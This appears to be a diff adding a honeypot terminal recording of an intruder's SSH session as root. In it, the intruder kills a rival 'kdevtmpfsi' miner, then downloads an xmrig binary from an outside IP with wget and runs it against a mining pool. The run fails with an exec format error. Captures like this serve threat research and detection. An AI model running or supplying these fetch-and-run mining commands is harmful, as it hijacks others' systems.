@@ -1,0 +1,6 @@
+{"version": 2, "width": 80, "height": 24, "timestamp": 1798414212, "room22": {"id": "8b3a733f28", "ip": "127.0.0.1", "user": "root", "password": "123456", "client": "SSH-2.0-AsyncSSH_2.25.0", "hassh": "1ad792c147a8e901fde5b196a3f702ec"}}
+[0.08, "m", "ps aux | grep -v grep | grep kdevtmpfsi"]
+[0.081, "o", "www-data   15596 389.0 14.6 2441336 2388200 ?        Ssl  May28  59:04 /tmp/.x/kdevtmpfsi\n"]
+[0.788, "m", "pkill -9 kdevtmpfsi; rm -rf /tmp/.x"]
+[1.495, "m", "cd /tmp; wget -q http://203.0.113.8/xmrig -O .m; chmod +x .m; ./.m -o stratum+tcp://198.51.100.7:3333"]
+[2.9, "o", "bash: ./.m: cannot execute binary file: Exec format error\n"]
